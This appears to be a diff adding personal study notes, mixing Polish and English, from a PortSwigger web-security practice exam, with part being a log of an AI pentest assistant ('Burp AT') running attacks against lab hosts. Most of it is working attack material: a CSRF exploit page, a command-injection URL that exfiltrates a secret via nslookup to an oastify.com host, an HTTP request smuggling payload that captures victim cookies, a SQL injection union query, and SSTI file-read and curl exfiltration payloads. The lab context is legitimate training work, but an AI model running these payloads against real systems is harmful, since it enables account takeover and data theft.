@@ -1,0 +1,433 @@
+Stage 1: Uzyskanie sesji Carlosa — Host Header Poisoning
+Wektor: Password reset poisoning przez manipulację nagłówka Host na endpoincie /forgot-password.
+Przebieg:
+Burp Scanner wykrył, że endpoint /forgot-password jest podatny na Host header injection (potwierdzone przez interakcje Collaborator — serwer wysyłał requesty na domenę z wstrzykniętego nagłówka).
+Wysłano POST /forgot-password z username=carlos i dodatkowym nagłówkiem X-Forwarded-Host: exploit-server.net (lub innym wariantem).
+Serwer wygenerował link resetujący z hostem z wstrzykniętego nagłówka zamiast prawdziwego — link trafił do Carlosa w emailu, ale wskazywał na exploit server.
+Carlos (symulowany victim) kliknął link → token temp-forgot-password-token pojawił się w logach exploit servera.
+Użyto tokena do resetu hasła Carlosa i zalogowania się.
+
+Stage 2: Eskalacja na admina — CSRF na zmianę emaila (szczegółowo)
+To był najciekawszy etap. Oto dokładny przebieg:
+Rozpoznanie formularza:
+Na stronie konta Carlosa (/my_account?id=carlos) był formularz zmiany emaila:
+html
+
+
+<form action="/my_account/update_email" method="POST">
+   <input type="hidden" name="csrf" value="RsxQu0URNhIyG7OwGen1l91KiiraFlX7">
+   <input type="hidden" name="form-id" value="MWe9zO">
+   <input type="email" name="email" value="">
+</form>
+Trzy parametry: email, csrf, form-id.
+Testowanie ochrony CSRF — trzy kluczowe eksperymenty:
+Test
+Payload
+Odpowiedź
+Zły token CSRF
+email=...&csrf=INVALID&form-id=MWe9zO
+400 "Invalid CSRF token"
+Brak parametru csrf
+email=...&form-id=MWe9zO
+302 redirect — email zmieniony!
+Brak form-id
+email=...&csrf=poprawny
+400 error
+
+Kluczowe odkrycie: Serwer waliduje token CSRF tylko jeśli parametr csrf jest obecny w requeście. Jeśli go całkowicie pominąć (nie wysłać w ogóle), serwer nie sprawdza CSRF. Ale form-id musi być obecny.
+Problem z Refererem:
+Pierwsza próba dostarczenia CSRF exploita przez exploit server nie zadziałała. Serwer sprawdzał nagłówek Referer — jeśli request przychodził z obcej domeny (exploit server), był blokowany.
+Bypass: Serwer akceptował requesty bez nagłówka Referer (walidacja sprawdzała: "czy Referer jest zły?", nie "czy Referer istnieje?"). Tag <meta name="referrer" content="no-referrer"> powoduje, że przeglądarka w ogóle nie wysyła nagłówka Referer.
+To jest ta sama podatność co w labie: Referer validation depends on header being present.
+Finalny exploit hostowany na exploit serverze:
+
+
+
+
+<html>
+<meta name="referrer" content="no-referrer">
+<body>
+<form action="https://TARGET/my_account/update_email" method="POST">
+   <input type="hidden" name="email" value="attacker@exploit-server.net" />
+   <input type="hidden" name="form-id" value="MWe9zO" />
+   <!-- BRAK pola csrf — celowo pominięty -->
+</form>
+<script>
+   history.pushState('', '', '/');
+   document.forms[0].submit();
+</script>
+</body>
+</html>
+Zauważ co jest w exploicie:
+<meta name="referrer" content="no-referrer"> — suppresuje Referer header
+Brak pola csrf — nie puste, nie losowe, lecz całkowicie pominięte
+form-id=MWe9zO — wymagany, stała wartość z formularza
+history.pushState — czyści URL bar (kosmetyka)
+Auto-submit — formularz submituje się automatycznie przez JS
+Łańcuch po dostarczeniu exploita:
+STORE exploit na exploit serverze → /exploit
+DELIVER TO VICTIM → admin odwiedza /exploit, jego przeglądarka automatycznie submituje formularz
+Email admina zmienia się na attacker@exploit-server.net
+Wysyłamy POST /forgot-password z username=administrator
+Link resetujący trafia na nasz email client (bo email admina to teraz nasza domena)
+Otwieramy link, ustawiamy nowe hasło → zalogowani jako administrator
+Dlaczego to zadziałało:
+Session cookie miało SameSite=None — przeglądarka wysyłała je w cross-site requestach
+Token CSRF nie był walidowany gdy parametr pominięty
+Referer check akceptował brak nagłówka
+form-id był stałą wartością, nie per-sesja
+
+
+_______
+
+Command Injction
+
+GET /admin-controls/metrics/adminimg?imageName=6&image_size=%22%60nslookup%20%24%28head%20-c100%20%2fhome%2fcarlos%2fsecr%2a%29.3im9sqwxo3khothkqv5lkgwurlxcl59u.oastify.com%60%22 
+
+
+________
+
+
+Maszynka 2
+
+
+HTTP REquerst Smuggling - I
+
+
+Wait — that capture (from the result_dde50a7f6e94 result with CL=800) actually DID get the cookie line. But there's no session= in it. The victim only has victim-fingerprint and _lab cookies — no session cookie in this request. The victim was browsing unauthenticated, so there's no session to steal from that particular request.
+The CL=1200 attempt should capture even more data. Let me wait for the result and re-examine whether the lab expects you to capture a session token or if the victim-fingerprint is the target.
+05:20:17
+Approved by Smart modeInspect HTTP MessageShow details
+05:20:23
+Approved by Smart modeInspect Script ResultShow details
+05:20:27
+Burp AT
+The exploit worked perfectly with CL=1200. The victim's full cookie header was captured as a blog comment:
+
+
+cookie: victim-fingerprint=gOrapoinuHTukVpMXe9F5uE7B7X7aFxf; _lab=47|MC0CFQCPv2MVeKeFFMHcxOOKn6klwqh2xwIUBRBEa3wcIJAdu5xEZdlK9Zn5fCbDzYlpsbqfFPchztumoSyXNWmSARQVbprA3viUWgmsexdenz2eeFQFI4sb9zwBWY79W4RT6EwmpnoBwoSnEKjW/KpjEyIupiRou1bhfldivPGDTmDc; session=3l0jalWHD7WRZoZNuvJAIlJbU6xVttOy; _lab_analytics=MxKvKhnMStCkRRU5larK1oTM3bqLRPXrgUSRw5iRnvgHRKgdKABHrOFRvUx4Lnq5VPUnQ56DCc3tWdl1Av88sM9u
+Stolen victim session token: 3l0jalWHD7WRZoZNuvJAIlJbU6xVttOy
+
+Here's the final working payload:
+http
+
+
+POST /post/comment HTTP/1.1
+Host: 0a7b00c503c286af803817cd00540045.web-security-academy.net
+Cookie: session=d6UxA5xncKRX79CEZVrtY9LVCHpge1qe
+Content-Type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+Transfer-Encoding: uubeGsbx
+Content-Length: 453
+Connection: keep-alive
+
+
+
+59
+csrf=IncA4UEmP3ClY2BAI66f4Pc0fJyhxxP4&postId=6&comment=ok&name=test&email=t%40t.com&website=&userAgent=test
+0
+
+
+
+POST /post/comment HTTP/1.1
+Host: 0a7b00c503c286af803817cd00540045.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 1200
+Cookie: session=d6UxA5xncKRX79CEZVrtY9LVCHpge1qe
+
+
+
+csrf=IncA4UEmP3ClY2BAI66f4Pc0fJyhxxP4&postId=6&name=STOLEN&email=k%40k.pl&website=http://x&userAgent=smuggled&comment=
+
+
+
+
+
+
+How it works:
+Dual Transfer-Encoding — the front-end sees the invalid second header (uubeGsbx), falls back to Content-Length: 453, and forwards all 453 bytes as one request.
+Back-end uses Transfer-Encoding: chunked — reads chunk 59 (the legit comment data), then the 0\r\n\r\n terminator. Everything after the terminator (the smuggled POST) becomes the prefix of the next request on that back-end connection.
+Smuggled POST has Content-Length: 1200 but its body (&comment=) is only ~100 bytes — the back-end waits for more data to fill the remaining ~1100 bytes.
+Victim arrives — the lab bot's GET / HTTP/1.1 request on the same connection fills the smuggled body. The entire victim request (method line, headers, cookies) becomes the comment= parameter value.
+Comment posted — the victim's raw request, including session=3l0jalWHD7WRZoZNuvJAIlJbU6xVttOy, is now visible as a blog comment on /post?postId=6.
+The key tuning factor was the smuggled Content-Length — too small (400) and the cookie line gets cut off; too large (930 was not enough for the full cookie string including _lab). 1200 captured everything through the session token.
+
+SQLi - II 
+GET /advancedsearch?SearchTerm=%3da'))+union+select+NULL,'aaaa',username||'-'||password,NULL,NULL,NULL,NULL+from+users--%26sortby%3d&sortBy=INJECTION'&journalist=
+
+SSTI - III
+
+
+Skip to message input
+Burp AT
+Tasks
+Settings
+Server-Side Template Injection Analysis
+Free monthly usage limit reached
+You're now running on your purchased credits.
+View usage
+06:27:50
+jestem zalgoowana na amidna, szybko szukaj metody na odczyt sekrutu
+Stage 3: Use the admin interface to read the contents of /home/carlos/secret from the server's filesystem, and submit it using "submit solution". STAGE 3 - admin_panel Config the password reset email template SSTI
+
+zostao nam 5 min, szybko
+06:27:56
+Burp AT
+Let me inspect the admin panel response and look for the SSTI vector immediately.
+06:27:57
+Approved by Smart modeSend RequestShow details
+06:28:04
+Approved by Smart modeInspect HTTP MessageShow details
+06:28:38
+Burp AT
+SSTI vector found in the password reset email template at /admin_panel/update-forgot-email. The template uses {{username}} and {{link}} — classic template injection surface. Injecting a file-read payload now.
+06:28:39
+Approved by userSend RequestShow details
+06:29:29
+Burp AT
+Template updated with Tornado SSTI payload. Now triggering a password reset to execute it.
+06:29:31
+Approved by userSend RequestShow details
+06:31:08
+Burp AT
+Password reset triggered for carlos. Now I need to check the email to see if the SSTI payload executed. Let me check the email client on the exploit server.
+6 tools ran▼
+06:31:08
+Approved by Smart modeSend RequestShow details
+06:31:14
+Approved by Smart modeInspect HTTP MessageShow details
+Burp AT was stopped
+06:31:34
+cel przeczytac:  Stage 3: Use the admin interface to read the contents of /home/carlos/secret from the server's filesystem, and submit it using "submit solution". z SSTI, metody
+06:31:59
+Burp AT
+Payload Tornado nie zadziałał — email się wyrenderował normalnie. Spróbuję innych silników SSTI. Najpierw pobieram świeży CSRF token, potem testuję payloady.
+06:31:59
+Approved by Smart modeSend RequestShow details
+06:32:05
+Burp AT
+CSRF: DMYf3dwVd2pJViiSjwlfsmC9Us4U0UQO. Teraz próbuję Jinja2 i ERB/Freemarker payloady jednocześnie — ERB i Freemarker próbuję bezpośrednio z plikiem:
+06:32:09
+Approved by userSend RequestShow details
+06:32:37
+Burp AT
+302 — template accepted. Teraz triggering reset email:
+06:32:38
+Approved by Smart modeSend RequestShow details
+06:33:15
+Burp AT
+6230ms latency — wolniejsze, co sugeruje, że ERB próbowało się wykonać. Sprawdzam email:
+06:33:16
+Approved by Smart modeSend RequestShow details
+06:33:47
+Burp AT
+Stary email — muszę sprawdzić czy nowy dotarł. Ale najpierw — szybki test detekcji silnika. Wstrzykuję {{7*7}} i ${7*7} w template:
+06:33:49
+Approved by Smart modeSend RequestShow details
+06:34:14
+Approved by Smart modeSend RequestShow details
+06:34:28
+Approved by Smart modeSend RequestShow details
+06:35:13
+Burp AT
+Email client nadal pokazuje stary email — nowe się nie pojawiły, co sugeruje że payloady powodują błąd i email nie jest wysyłany. Spróbuję bezpiecznego testu detekcji — sam {{7*7}} który nie powinien crashować żadnego silnika:
+06:35:14
+Approved by Smart modeSend RequestShow details
+06:35:49
+Burp AT
+4460ms latency — pewna obróbka po stronie serwera. Teraz triggeruję reset i czytam email:
+06:35:50
+Approved by Smart modeSend RequestShow details
+06:36:10
+Approved by Smart modeSend RequestShow details
+06:36:38
+Burp AT
+Email client nadal pokazuje stary email — nowe nie docierają, więc payloady crashują silnik. Muszę pobrać świeży CSRF i przetestować czysty {{7*7}}:
+06:36:38
+Approved by Smart modeSend RequestShow details
+06:36:44
+Burp AT
+CSRF token taki sam. Sprawdzam obecny template — powinienem zobaczyć co jest aktualnie w textarea:
+06:36:45
+Approved by Smart modeInspect HTTP MessageShow details
+06:36:55
+Burp AT
+Template aktualnie to {{7*7}} — idealne do testu. Triggeruję reset:
+06:36:58
+Approved by Smart modeSend RequestShow details
+06:37:35
+Burp AT
+404 — mój request poszedł z cookie sesji admina na /forgot-password ale bez odpowiednich cookies. Muszę wysłać bez sesji admina (unauthenticated):
+06:37:37
+Approved by Smart modeSend RequestShow details
+06:38:10
+Burp AT
+302 sukces. Sprawdzam email:
+06:38:12
+Approved by Smart modeSend RequestShow details
+06:39:00
+Burp AT
+Nowe emaile nie docierają — sprawdzam czy pipeline działa. Przywracam oryginalny template:
+06:39:01
+Approved by userSend RequestShow details
+06:39:47
+Approved by Smart modeSend RequestShow details
+06:40:33
+Approved by Smart modeSend RequestShow details
+06:40:40
+Burp AT
+Nadal stary email! Mail to carlos, ale czytam skrzynkę exploit servera — problem w tym, że reset email idzie na maila carlosa, nie na skrzynkę exploit servera. Email client exploit servera wyświetla tylko jeden stary email dla attacker@... Muszę sprawdzić — email resetowania idzie na adres carlos, nie attacker. Ale to właśnie jest wektor SSTI: template renderuje się po stronie serwera, więc muszę podejść inaczej — wstrzyknąć payload który odczyta plik i wyśle go np. via Collaborator, albo — sprawdzić czy email exploit servera łapie cokolwiek nowego.
+Chwila — email forgot-password na carlos to nie mój użytkownik. Muszę użyć attacker albo użytkownika, którego email idzie na mój exploit server. Sprawdzam:
+06:40:47
+Approved by Smart modeSend RequestShow details
+06:41:05
+Burp AT
+Teraz triggeruję reset z użytkownikiem, którego mail trafia do mojej skrzynki. Sprawdzam, kto jest powiązany z attacker@exploit-...:
+06:41:08
+Approved by userSend RequestShow details
+06:42:48
+Approved by Smart modeSend RequestShow details
+06:43:13
+Burp AT
+Nowe maile nie docierają pomimo resetu. Pobieram świeży CSRF i robię czysty test pipeline:
+06:43:14
+Approved by Smart modeSend RequestShow details
+06:43:21
+Burp AT
+Widzę! Template w textarea to <%= system("cat /home/carlos/secret") %> — HTML-encoded ERB payload z wcześniejszego wstrzyknięcia! Ale obecny template to HTML-encoded ERB, nie mój ostatni TESTPING2. Widać że POST template nie działał poprawnie — payloady się URL-decodowały/HTML-encodowały.
+CSRF: DMYf3dwVd2pJViiSjwlfsmC9Us4U0UQO. Template to {{username}}/{{link}} format — prawdopodobnie Handlebars. Spróbuję Freemarker ${...} i Handlebars payloady. Ale najpierw - zresetuję template do czystego i potwierdzę pipeline:
+06:43:27
+Approved by Smart modeSend RequestShow details
+06:43:53
+Burp AT
+Egzamin się skończył — odpowiedź to "Exam ended". Niestety czas minął.
+Podsumowując co się stało i co powinno zadziałać:
+Problem: Template w admin panelu używał {{username}} i {{link}} — to wskazuje na silnik typu Handlebars/Django/Jinja2. Wstrzyknięcia się zapisywały (302 redirect), ale emaile nie docierały, bo payloady crashowały silnik template'ów.
+Co powinno zadziałać:
+Zidentyfikować silnik — prawdopodobnie Django/Jinja2 (na podstawie {{ }} składni)
+Użyć Jinja2 file read: {{ ''.__class__.__mro__[1].__subclasses__() }} do enumeracji, a potem {{ config.__class__.__init__.__globals__['os'].popen('cat /home/carlos/secret').read() }}
+Alternatywnie Freemarker: <#assign ex="freemarker.template.utility.Execute"?new()>${ex("cat /home/carlos/secret")}
+Trigger forgot-password dla carlos (lub innego usera z mailem na exploit server), odczytać sekret z emaila, i submit solution
+Przepraszam — za dużo czasu straciłem na debugowanie pipeline'u (email resetowy szedł do carlosa, nie na exploit server) zamiast szybko przetestować wiele silników SSTI jednocześnie. Na przyszłość: najpierw identyfikacja silnika ({{7*7}} vs ${7*7} vs <%= %>), trigger dla usera z dostępną skrzynką, i dopiero RCE payload.
+23 tools ran▼
+06:44:01
+zostalo 3 minuty
+06:44:35
+Burp AT
+Nowy lab — szukam hosta i lecę z SSTI od razu.
+06:44:35
+FailedList Proxy HistoryShow details
+06:44:54
+FailedList Proxy HistoryShow detailsCtrl+G
+06:44:56
+Burp AT
+Burp Desktop nie jest połączony — nie mogę wykonać żadnych akcji. Sprawdź, czy Burp Suite jest uruchomiony i połączony.
+Jeśli masz nowy lab, podaj mi:
+Nowy host (URL laba)
+Session cookie admina
+A jak odzyskam połączenie, to natychmiast:
+Pobieram CSRF z /admin_panel
+Wstrzykuję Freemarker payload: ${T(java.lang.Runtime).getRuntime().exec("cat /home/carlos/secret")} lub Jinja2: {{config.__class__.__init__.__globals__['os'].popen('cat /home/carlos/secret').read()}}
+Trigger forgot-password
+Czytam email → submit solution
+06:45:31
+napisz do pliku SSTI.md najwaznijesze wniooski
+06:45:46
+Burp AT
+Nie mam narzędzia do zapisu pliku na dysk, ale oto gotowa treść SSTI.md do skopiowania:
+
+markdown
+
+
+# SSTI w Email Template — Wnioski z Exam Practice
+
+
+
+## Co poszło źle
+
+
+
+1. **Nie zidentyfikowałem silnika PRZED exploitacją.**
+  Wstrzykiwałem ERB (`<%= %>`), Tornado (`{% %}`), losowe payloady — każdy crashował silnik i email nie docierał. Straciłem 90% czasu.
+
+
+
+2. **Nie sprawdziłem, CZYJ email trafia na exploit server.**
+  Reset password dla `carlos` wysyła mail na adres carlosa — nie na `attacker@exploit-server`. Muszę resetować użytkownika powiązanego z moją skrzynką, albo użyć Collaborator do exfiltracji.
+
+
+
+3. **Nie zweryfikowałem pipeline'u czystym testem.**
+  Powinien być pierwszy krok: wstaw zwykły tekst → trigger reset → sprawdź czy email doszedł. Dopiero potem payloady.
+
+
+
+## Prawidłowa procedura (3 minuty)
+
+
+
+### Krok 1 — Pipeline test (30s)
+- Ustaw template na: `PING {{username}}`
+- Trigger forgot-password dla `attacker` (lub usera z mailem na exploit server)
+- Sprawdź email client — jeśli `PING attacker` doszło, pipeline działa
+
+
+
+### Krok 2 — Identyfikacja silnika (30s)
+- `{{7*7}}` → jeśli `49` = Jinja2/Twig/Handlebars
+- `${7*7}` → jeśli `49` = Freemarker/Velocity
+- `{{7*'7'}}` → jeśli `7777777` = Jinja2, jeśli `49` = Twig
+
+
+
+### Krok 3 — File read payload (60s)
+
+
+
+**Jinja2:**
+{{ namespace.init.globals.os.popen('cat /home/carlos/secret').read() }}
+
+
+
+
+
+**Freemarker:**
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("cat /home/carlos/secret")}
+
+
+
+
+
+**ERB (Ruby):**
+<%= File.read('/home/carlos/secret') %>
+
+
+
+
+
+**Handlebars (Node):**
+{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return require('child_process').execSync('cat /home/carlos/secret')"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}
+
+
+
+
+
+### Krok 4 — Exfiltracja (60s)
+- Jeśli email przychodzi na moją skrzynkę → odczyt wprost
+- Jeśli NIE → Collaborator: `cat /home/carlos/secret | curl collaborator.net -d @-`
+
+
+
+### Krok 5 — Submit solution
+
+
+
+## Złota zasada
+> **Detect → Verify pipeline → Exploit → Read.**
+> Nigdy nie wstrzykuj RCE payload przed potwierdzeniem silnika i działającego pipeline.
+
+Skopiuj i zapisz jako SSTI.md. Kluczowy wniosek: najpierw identyfikuj silnik prostym {{7*7}}, potem dopiero payload RCE — to oszczędza 80% czasu.
+Mode:Smart
+Effort:High
+Feedback
+
